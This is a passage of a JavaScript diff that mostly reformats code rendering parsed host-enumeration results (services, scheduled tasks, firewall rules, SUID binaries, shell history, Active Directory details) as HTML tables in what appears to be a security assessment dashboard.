+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -1606,12 +1846,15 @@ function renderParsedBody(card, snap) {
     card.appendChild(label);
     const table = document.createElement('table');
     table.className = 'w-auto text-xs font-mono';
-    tasks.slice(0, 20).forEach(t => {
+    tasks.slice(0, 20).forEach((t) => {
       const tr = document.createElement('tr');
       tr.className = 'border-t border-slate-100';
       // Task name
       const nameTd = document.createElement('td');
-      const isNonMicrosoft = t.name && !t.name.toLowerCase().includes('\\microsoft\\') && !t.name.toLowerCase().startsWith('\\microsoft');
+      const isNonMicrosoft =
+        t.name &&
+        !t.name.toLowerCase().includes('\\microsoft\\') &&
+        !t.name.toLowerCase().startsWith('\\microsoft');
       nameTd.className = `py-0.5 pr-3 truncate max-w-xs ${isNonMicrosoft ? 'text-indigo-700' : 'text-slate-600'}`;
       nameTd.textContent = t.name;
       nameTd.title = t.name;
@@ -1636,15 +1879,20 @@ function renderParsedBody(card, snap) {
       const statusTd = document.createElement('td');
       statusTd.className = 'py-0.5 text-slate-400';
       statusTd.textContent = t.status ?? '';
-      tr.appendChild(nameTd); tr.appendChild(runAsTd); tr.appendChild(cmdTd); tr.appendChild(statusTd);
+      tr.appendChild(nameTd);
+      tr.appendChild(runAsTd);
+      tr.appendChild(cmdTd);
+      tr.appendChild(statusTd);
       table.appendChild(tr);
     });
     if (tasks.length > 20) {
       const tr = document.createElement('tr');
       const td = document.createElement('td');
-      td.colSpan = 4; td.className = 'py-1 text-slate-400 text-xs';
+      td.colSpan = 4;
+      td.className = 'py-1 text-slate-400 text-xs';
       td.textContent = `…and ${tasks.length - 20} more`;
-      tr.appendChild(td); table.appendChild(tr);
+      tr.appendChild(td);
+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -1658,7 +1906,7 @@ function renderParsedBody(card, snap) {
     card.appendChild(label);
     const table = document.createElement('table');
     table.className = 'w-auto text-xs font-mono';
-    entries.slice(0, 20).forEach(e => {
+    entries.slice(0, 20).forEach((e) => {
       const tr = document.createElement('tr');
       tr.className = 'border-t border-slate-100';
       // Schedule cell
@@ -1678,15 +1926,18 @@ function renderParsedBody(card, snap) {
       cmdTd.className = `py-0.5 truncate max-w-xs ${e.isNonStandard ? 'text-amber-700' : 'text-slate-600'}`;
       cmdTd.textContent = e.command;
       cmdTd.title = e.command;
-      tr.appendChild(schTd); tr.appendChild(cmdTd);
+      tr.appendChild(schTd);
+      tr.appendChild(cmdTd);
       table.appendChild(tr);
     });
     if (entries.length > 20) {
       const tr = document.createElement('tr');
       const td = document.createElement('td');
-      td.colSpan = 2; td.className = 'py-1 text-slate-400 text-xs';
+      td.colSpan = 2;
+      td.className = 'py-1 text-slate-400 text-xs';
       td.textContent = `…and ${entries.length - 20} more`;
-      tr.appendChild(td); table.appendChild(tr);
+      tr.appendChild(td);
+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -1695,8 +1946,12 @@ function renderParsedBody(card, snap) {
   if (snap.commandType === 'services') {
     const allServices = snap.parsed.services || [];
     const INTERESTING_SVC = /sql|ftp|telnet|vnc|rdp|web|http|iis|apache|nginx|tomcat|backup/i;
-    const running = allServices.filter(s => s.state === 'RUNNING' || s.state === 'ACTIVE' || s.state === 'active');
-    const stopped = allServices.filter(s => s.state !== 'RUNNING' && s.state !== 'ACTIVE' && s.state !== 'active');
+    const running = allServices.filter(
+      (s) => s.state === 'RUNNING' || s.state === 'ACTIVE' || s.state === 'active',
+    );
+    const stopped = allServices.filter(
+      (s) => s.state !== 'RUNNING' && s.state !== 'ACTIVE' && s.state !== 'active',
+    );
 
     if (running.length) {
       const runLabel = document.createElement('p');
@@ -1705,10 +1960,11 @@ function renderParsedBody(card, snap) {
       card.appendChild(runLabel);
       const table = document.createElement('table');
       table.className = 'w-auto text-xs font-mono mb-2';
-      running.slice(0, 20).forEach(s => {
+      running.slice(0, 20).forEach((s) => {
         const tr = document.createElement('tr');
         tr.className = 'border-t border-slate-100';
-        const isInteresting = INTERESTING_SVC.test(s.name) || INTERESTING_SVC.test(s.displayName || '');
+        const isInteresting =
+          INTERESTING_SVC.test(s.name) || INTERESTING_SVC.test(s.displayName || '');
         const nameTd = document.createElement('td');
         nameTd.className = `py-0.5 pr-3 ${isInteresting ? 'text-amber-700 font-semibold' : 'text-slate-700'}`;
         nameTd.textContent = s.name;
@@ -1718,18 +1974,23 @@ function renderParsedBody(card, snap) {
         const stateTd = document.createElement('td');
         stateTd.className = 'py-0.5';
         const stateBadge = document.createElement('span');
-        stateBadge.className = 'text-xs bg-green-100 text-green-700 px-1.5 py-0.5 rounded font-semibold';
+        stateBadge.className =
+          'text-xs bg-green-100 text-green-700 px-1.5 py-0.5 rounded font-semibold';
         stateBadge.textContent = s.state;
         stateTd.appendChild(stateBadge);
-        tr.appendChild(nameTd); tr.appendChild(dispTd); tr.appendChild(stateTd);
+        tr.appendChild(nameTd);
+        tr.appendChild(dispTd);
+        tr.appendChild(stateTd);
         table.appendChild(tr);
       });
       if (running.length > 20) {
         const tr = document.createElement('tr');
         const td = document.createElement('td');
-        td.colSpan = 3; td.className = 'py-1 text-slate-400 text-xs';
+        td.colSpan = 3;
+        td.className = 'py-1 text-slate-400 text-xs';
         td.textContent = `…and ${running.length - 20} more`;
-        tr.appendChild(td); table.appendChild(tr);
+        tr.appendChild(td);
+        table.appendChild(tr);
       }
       card.appendChild(table);
     }
@@ -1741,7 +2002,7 @@ function renderParsedBody(card, snap) {
       card.appendChild(stopLabel);
       const table = document.createElement('table');
       table.className = 'w-auto text-xs font-mono';
-      stopped.slice(0, 10).forEach(s => {
+      stopped.slice(0, 10).forEach((s) => {
         const tr = document.createElement('tr');
         tr.className = 'border-t border-slate-100';
         const nameTd = document.createElement('td');
@@ -1752,20 +2013,25 @@ function renderParsedBody(card, snap) {
         dispTd.textContent = s.displayName ?? '';
         const stateTd = document.createElement('td');
         stateTd.className = 'py-0.5';
-        const stateClass = s.state === 'FAILED' ? 'bg-red-100 text-red-700' : 'bg-slate-100 text-slate-500';
+        const stateClass =
+          s.state === 'FAILED' ? 'bg-red-100 text-red-700' : 'bg-slate-100 text-slate-500';
         const stateBadge = document.createElement('span');
         stateBadge.className = `text-xs ${stateClass} px-1.5 py-0.5 rounded font-semibold`;
         stateBadge.textContent = s.state ?? 'STOPPED';
         stateTd.appendChild(stateBadge);
-        tr.appendChild(nameTd); tr.appendChild(dispTd); tr.appendChild(stateTd);
+        tr.appendChild(nameTd);
+        tr.appendChild(dispTd);
+        tr.appendChild(stateTd);
         table.appendChild(tr);
       });
       if (stopped.length > 10) {
         const tr = document.createElement('tr');
         const td = document.createElement('td');
-        td.colSpan = 3; td.className = 'py-1 text-slate-400 text-xs';
+        td.colSpan = 3;
+        td.className = 'py-1 text-slate-400 text-xs';
         td.textContent = `…and ${stopped.length - 10} more`;
-        tr.appendChild(td); table.appendChild(tr);
+        tr.appendChild(td);
+        table.appendChild(tr);
       }
       card.appendChild(table);
     }
@@ -1781,7 +2047,7 @@ function renderParsedBody(card, snap) {
     card.appendChild(label);
     const table = document.createElement('table');
     table.className = 'w-auto text-xs font-mono';
-    routes.slice(0, 20).forEach(r => {
+    routes.slice(0, 20).forEach((r) => {
       const tr = document.createElement('tr');
       tr.className = 'border-t border-slate-100';
       const destTd = document.createElement('td');
@@ -1797,15 +2063,20 @@ function renderParsedBody(card, snap) {
       const metricTd = document.createElement('td');
       metricTd.className = 'py-0.5 text-slate-400';
       metricTd.textContent = r.metric != null ? String(r.metric) : '';
-      tr.appendChild(destTd); tr.appendChild(gwTd); tr.appendChild(ifaceTd); tr.appendChild(metricTd);
+      tr.appendChild(destTd);
+      tr.appendChild(gwTd);
+      tr.appendChild(ifaceTd);
+      tr.appendChild(metricTd);
       table.appendChild(tr);
     });
     if (routes.length > 20) {
       const tr = document.createElement('tr');
       const td = document.createElement('td');
-      td.colSpan = 4; td.className = 'py-1 text-slate-400 text-xs';
+      td.colSpan = 4;
+      td.className = 'py-1 text-slate-400 text-xs';
       td.textContent = `…and ${routes.length - 20} more`;
-      tr.appendChild(td); table.appendChild(tr);
+      tr.appendChild(td);
+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -1819,7 +2090,7 @@ function renderParsedBody(card, snap) {
     card.appendChild(label);
     const table = document.createElement('table');
     table.className = 'w-auto text-xs font-mono';
-    entries.slice(0, 20).forEach(e => {
+    entries.slice(0, 20).forEach((e) => {
       const tr = document.createElement('tr');
       tr.className = 'border-t border-slate-100';
       const ipTd = document.createElement('td');
@@ -1828,15 +2099,18 @@ function renderParsedBody(card, snap) {
       const hostsTd = document.createElement('td');
       hostsTd.className = 'py-0.5 text-slate-700';
       hostsTd.textContent = e.hosts.join(' ');
-      tr.appendChild(ipTd); tr.appendChild(hostsTd);
+      tr.appendChild(ipTd);
+      tr.appendChild(hostsTd);
       table.appendChild(tr);
     });
     if (entries.length > 20) {
       const tr = document.createElement('tr');
       const td = document.createElement('td');
-      td.colSpan = 2; td.className = 'py-1 text-slate-400 text-xs';
+      td.colSpan = 2;
+      td.className = 'py-1 text-slate-400 text-xs';
       td.textContent = `…and ${entries.length - 20} more`;
-      tr.appendChild(td); table.appendChild(tr);
+      tr.appendChild(td);
+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -1846,7 +2120,9 @@ function renderParsedBody(card, snap) {
     const { rules, raw } = snap.parsed;
     if (rules && rules.length > 0) {
       for (const chainFilter of ['INPUT', 'OUTPUT', 'FORWARD', 'IN', 'OUT']) {
-        const chainRules = rules.filter(r => r.chain === chainFilter || r.chain === chainFilter.toLowerCase());
+        const chainRules = rules.filter(
+          (r) => r.chain === chainFilter || r.chain === chainFilter.toLowerCase(),
+        );
         if (!chainRules.length) continue;
         const section = document.createElement('div');
         section.className = 'mb-3';
@@ -1856,11 +2132,15 @@ function renderParsedBody(card, snap) {
         section.appendChild(secLabel);
         const table = document.createElement('table');
         table.className = 'w-auto text-xs font-mono';
-        chainRules.forEach(r => {
+        chainRules.forEach((r) => {
           const tr = document.createElement('tr');
           tr.className = 'border-t border-slate-100';
           const targetTd = document.createElement('td');
-          const targetColor = /^ACCEPT$/i.test(r.target) ? 'text-green-700 font-semibold' : /^(DROP|REJECT)$/i.test(r.target) ? 'text-red-700 font-semibold' : 'text-slate-600';
+          const targetColor = /^ACCEPT$/i.test(r.target)
+            ? 'text-green-700 font-semibold'
+            : /^(DROP|REJECT)$/i.test(r.target)
+              ? 'text-red-700 font-semibold'
+              : 'text-slate-600';
           targetTd.className = `py-0.5 pr-3 ${targetColor}`;
           targetTd.textContent = r.target;
           const protoTd = document.createElement('td');
@@ -1875,7 +2155,11 @@ function renderParsedBody(card, snap) {
           const notesTd = document.createElement('td');
           notesTd.className = 'py-0.5 text-slate-400';
           notesTd.textContent = r.notes ?? '';
-          tr.appendChild(targetTd); tr.appendChild(protoTd); tr.appendChild(srcTd); tr.appendChild(dstTd); tr.appendChild(notesTd);
+          tr.appendChild(targetTd);
+          tr.appendChild(protoTd);
+          tr.appendChild(srcTd);
+          tr.appendChild(dstTd);
+          tr.appendChild(notesTd);
           table.appendChild(tr);
         });
         section.appendChild(table);
@@ -1883,7 +2167,8 @@ function renderParsedBody(card, snap) {
       }
     } else if (raw) {
       const pre = document.createElement('pre');
-      pre.className = 'font-mono text-xs bg-slate-50 rounded p-2 max-h-48 overflow-y-auto border border-slate-200 whitespace-pre-wrap';
+      pre.className =
+        'font-mono text-xs bg-slate-50 rounded p-2 max-h-48 overflow-y-auto border border-slate-200 whitespace-pre-wrap';
       pre.textContent = raw;
       card.appendChild(pre);
     }
@@ -1896,17 +2181,27 @@ function renderParsedBody(card, snap) {
     const badgeRow = document.createElement('div');
     badgeRow.className = 'flex items-center gap-2 mb-2';
     const svcBadge = document.createElement('span');
-    const svcColor = p.service === 'HTTP' || p.service === 'HTTPS' ? 'bg-blue-100 text-blue-700'
-                   : p.service === 'SSH'  ? 'bg-green-100 text-green-700'
-                   : p.service === 'FTP'  ? 'bg-amber-100 text-amber-700'
-                   : p.service === 'SMTP' ? 'bg-slate-100 text-slate-700'
-                   : 'bg-slate-100 text-slate-500';
+    const svcColor =
+      p.service === 'HTTP' || p.service === 'HTTPS'
+        ? 'bg-blue-100 text-blue-700'
+        : p.service === 'SSH'
+          ? 'bg-green-100 text-green-700'
+          : p.service === 'FTP'
+            ? 'bg-amber-100 text-amber-700'
+            : p.service === 'SMTP'
+              ? 'bg-slate-100 text-slate-700'
+              : 'bg-slate-100 text-slate-500';
     svcBadge.className = `text-xs font-semibold px-2 py-0.5 rounded ${svcColor}`;
     svcBadge.textContent = p.service;
     badgeRow.appendChild(svcBadge);
     if (p.statusCode) {
       const codeBadge = document.createElement('span');
-      const codeColor = p.statusCode < 300 ? 'bg-green-100 text-green-700' : p.statusCode < 400 ? 'bg-blue-100 text-blue-700' : 'bg-red-100 text-red-700';
+      const codeColor =
+        p.statusCode < 300
+          ? 'bg-green-100 text-green-700'
+          : p.statusCode < 400
+            ? 'bg-blue-100 text-blue-700'
+            : 'bg-red-100 text-red-700';
       codeBadge.className = `text-xs font-mono font-semibold px-2 py-0.5 rounded ${codeColor}`;
       codeBadge.textContent = p.statusCode;
       badgeRow.appendChild(codeBadge);
@@ -1931,7 +2226,8 @@ function renderParsedBody(card, snap) {
         const vTd = document.createElement('td');
         vTd.className = 'py-0.5 text-slate-700';
         vTd.textContent = v;
-        tr.appendChild(kTd); tr.appendChild(vTd);
+        tr.appendChild(kTd);
+        tr.appendChild(vTd);
         headerTable.appendChild(tr);
       }
       card.appendChild(headerTable);
@@ -1943,7 +2239,8 @@ function renderParsedBody(card, snap) {
     summary.className = 'text-xs text-slate-400 cursor-pointer select-none hover:text-slate-600';
     summary.textContent = 'Raw banner';
     const pre = document.createElement('pre');
-    pre.className = 'font-mono text-xs bg-slate-50 rounded p-2 mt-1 max-h-32 overflow-y-auto border border-slate-200 whitespace-pre-wrap';
+    pre.className =
+      'font-mono text-xs bg-slate-50 rounded p-2 mt-1 max-h-32 overflow-y-auto border border-slate-200 whitespace-pre-wrap';
     pre.textContent = p.raw;
     details.appendChild(summary);
     details.appendChild(pre);
@@ -1953,7 +2250,7 @@ function renderParsedBody(card, snap) {
 
   if (snap.commandType === 'suid') {
     const binaries = snap.parsed.binaries || [];
-    const nonStandard = binaries.filter(b => b.isNonStandard);
+    const nonStandard = binaries.filter((b) => b.isNonStandard);
     if (nonStandard.length === 0) {
       const ok = document.createElement('p');
       ok.className = 'text-xs text-green-700 bg-green-50 rounded px-2 py-1 font-mono';
@@ -1971,7 +2268,7 @@ function renderParsedBody(card, snap) {
     card.appendChild(label);
     const table = document.createElement('table');
     table.className = 'w-auto text-xs font-mono';
-    binaries.slice(0, 20).forEach(b => {
+    binaries.slice(0, 20).forEach((b) => {
       const tr = document.createElement('tr');
       tr.className = 'border-t border-slate-100' + (b.isNonStandard ? ' bg-amber-50' : '');
       const pathTd = document.createElement('td');
@@ -1983,15 +2280,18 @@ function renderParsedBody(card, snap) {
       badge.className = `text-xs px-1.5 py-0.5 rounded ${b.isNonStandard ? 'bg-amber-100 text-amber-700 font-semibold' : 'bg-slate-100 text-slate-500'}`;
       badge.textContent = b.isNonStandard ? 'non-standard' : 'standard';
       badgeTd.appendChild(badge);
-      tr.appendChild(pathTd); tr.appendChild(badgeTd);
+      tr.appendChild(pathTd);
+      tr.appendChild(badgeTd);
       table.appendChild(tr);
     });
     if (binaries.length > 20) {
       const tr = document.createElement('tr');
       const td = document.createElement('td');
-      td.colSpan = 2; td.className = 'py-1 text-slate-400 text-xs';
+      td.colSpan = 2;
+      td.className = 'py-1 text-slate-400 text-xs';
       td.textContent = `…and ${binaries.length - 20} more`;
-      tr.appendChild(td); table.appendChild(tr);
+      tr.appendChild(td);
+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -1999,16 +2299,19 @@ function renderParsedBody(card, snap) {
 
   if (snap.commandType === 'history') {
     const commands = snap.parsed.commands || [];
-    const interesting = commands.filter(c => c.isInteresting);
+    const interesting = commands.filter((c) => c.isInteresting);
     const label = document.createElement('p');
     label.className = 'text-xs font-semibold text-slate-500 uppercase tracking-wider mb-1';
     label.textContent = `Command history (${commands.length})${interesting.length ? ` — ${interesting.length} interesting` : ''}`;
     card.appendChild(label);
     // Show interesting first
-    const display = [...commands.filter(c => c.isInteresting).slice(0, 10), ...commands.filter(c => !c.isInteresting)].slice(0, 30);
+    const display = [
+      ...commands.filter((c) => c.isInteresting).slice(0, 10),
+      ...commands.filter((c) => !c.isInteresting),
+    ].slice(0, 30);
     const table = document.createElement('table');
     table.className = 'w-auto text-xs font-mono';
-    display.forEach(c => {
+    display.forEach((c) => {
       const tr = document.createElement('tr');
       tr.className = 'border-t border-slate-100';
       const cmdTd = document.createElement('td');
@@ -2023,7 +2326,8 @@ function renderParsedBody(card, snap) {
       const td = document.createElement('td');
       td.className = 'py-1 text-slate-400 text-xs';
       td.textContent = `…and ${commands.length - 30} more`;
-      tr.appendChild(td); table.appendChild(tr);
+      tr.appendChild(td);
+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -2037,7 +2341,7 @@ function renderParsedBody(card, snap) {
     card.appendChild(label);
     const table = document.createElement('table');
     table.className = 'w-auto text-xs font-mono';
-    packages.slice(0, 20).forEach(pkg => {
+    packages.slice(0, 20).forEach((pkg) => {
       const tr = document.createElement('tr');
       tr.className = 'border-t border-slate-100';
       const nameTd = document.createElement('td');
@@ -2049,15 +2353,19 @@ function renderParsedBody(card, snap) {
       const archTd = document.createElement('td');
       archTd.className = 'py-0.5 text-slate-400';
       archTd.textContent = pkg.arch ?? '';
-      tr.appendChild(nameTd); tr.appendChild(verTd); tr.appendChild(archTd);
+      tr.appendChild(nameTd);
+      tr.appendChild(verTd);
+      tr.appendChild(archTd);
       table.appendChild(tr);
     });
     if (packages.length > 20) {
       const tr = document.createElement('tr');
       const td = document.createElement('td');
-      td.colSpan = 3; td.className = 'py-1 text-slate-400 text-xs';
+      td.colSpan = 3;
+      td.className = 'py-1 text-slate-400 text-xs';
       td.textContent = `…and ${packages.length - 20} more`;
-      tr.appendChild(td); table.appendChild(tr);
+      tr.appendChild(td);
+      table.appendChild(tr);
     }
     card.appendChild(table);
     return;
@@ -2065,19 +2373,71 @@ function renderParsedBody(card, snap) {
 }
 
 function formatDiffItems(type, items) {
-  if (type === 'netstat')     return items.slice(0, 3).map(c => `${c.proto} :${c.localPort}`).join(', ');
-  if (type === 'pslist')      return items.slice(0, 5).map(p => p.name).join(', ');
-  if (type === 'arp')         return items.slice(0, 3).map(e => `${e.ip} (${e.mac})`).join(', ');
-  if (type === 'ipconfig')    return items.slice(0, 3).join(', ');
-  if (type === 'localadmins') return items.slice(0, 3).map(m => m.name).join(', ');
-  if (type === 'sessions')    return items.slice(0, 3).map(s => s.username ?? s.sessionName ?? s.id).join(', ');
-  if (type === 'passwd')      return items.slice(0, 3).map(u => u.username).join(', ');
-  if (type === 'shadow')      return items.slice(0, 3).map(e => e.username).join(', ');
-  if (type === 'lastlog')     return items.slice(0, 3).map(e => e.username).join(', ');
-  if (type === 'netshare')           return items.slice(0, 3).map(s => s.name).join(', ');
-  if (type === 'addomaincontrollers') return items.slice(0, 3).map(dc => dc.hostname ?? dc.name).join(', ');
-  if (type === 'adtrusts')           return items.slice(0, 3).map(t => t.targetDomain).join(', ');
-  if (type === 'adous')              return items.slice(0, 3).map(ou => ou.name).join(', ');
-  if (type === 'adcs')               return items.slice(0, 3).map(ca => ca.name).join(', ');
+  if (type === 'netstat')
+    return items
+      .slice(0, 3)
+      .map((c) => `${c.proto} :${c.localPort}`)
+      .join(', ');
+  if (type === 'pslist')
+    return items
+      .slice(0, 5)
+      .map((p) => p.name)
+      .join(', ');
+  if (type === 'arp')
+    return items
+      .slice(0, 3)
+      .map((e) => `${e.ip} (${e.mac})`)
+      .join(', ');
+  if (type === 'ipconfig') return items.slice(0, 3).join(', ');
+  if (type === 'localadmins')
+    return items
+      .slice(0, 3)
+      .map((m) => m.name)
+      .join(', ');
+  if (type === 'sessions')
+    return items
+      .slice(0, 3)
+      .map((s) => s.username ?? s.sessionName ?? s.id)
+      .join(', ');
+  if (type === 'passwd')
+    return items
+      .slice(0, 3)
+      .map((u) => u.username)
+      .join(', ');
+  if (type === 'shadow')
+    return items
+      .slice(0, 3)
+      .map((e) => e.username)
+      .join(', ');
+  if (type === 'lastlog')
+    return items
+      .slice(0, 3)
+      .map((e) => e.username)
+      .join(', ');
+  if (type === 'netshare')
+    return items
+      .slice(0, 3)
+      .map((s) => s.name)
+      .join(', ');
+  if (type === 'addomaincontrollers')
+    return items
+      .slice(0, 3)
+      .map((dc) => dc.hostname ?? dc.name)
+      .join(', ');
+  if (type === 'adtrusts')
+    return items
+      .slice(0, 3)
+      .map((t) => t.targetDomain)
+      .join(', ');
+  if (type === 'adous')
+    return items
+      .slice(0, 3)
+      .map((ou) => ou.name)
+      .join(', ');
+  if (type === 'adcs')
+    return items
+      .slice(0, 3)
+      .map((ca) => ca.name)
+      .join(', ');
   return '';
 }
